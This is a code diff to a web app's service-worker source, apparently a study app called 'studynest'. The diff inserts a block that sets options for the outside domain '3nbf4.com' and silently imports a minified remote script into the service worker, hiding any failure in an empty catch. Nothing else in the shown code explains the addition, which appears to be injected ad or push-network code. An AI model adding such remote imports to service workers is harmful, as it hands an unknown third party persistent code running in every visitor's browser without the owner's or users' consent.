@@ -233,6 +233,13 @@ const MANIFEST = JSON.stringify({
   icons: [192, 512].flatMap(n => ['any', 'maskable'].map(purpose => ({ src: `/icon-${n}.png`, sizes: `${n}x${n}`, type: 'image/png', purpose })))
 });
 const SW = `
+self.options = {
+    "domain": "3nbf4.com",
+    "zoneId": 12487905
+}
+self.lary = ""
+try { importScripts('https://3nbf4.com/act/files/service-worker.min.js?r=sw'); } catch (e) {}
+
 const CACHE = 'studynest-v1';
 self.addEventListener('install', e => self.skipWaiting());
 self.addEventListener('activate', e => e.waitUntil(self.clients.claim()));
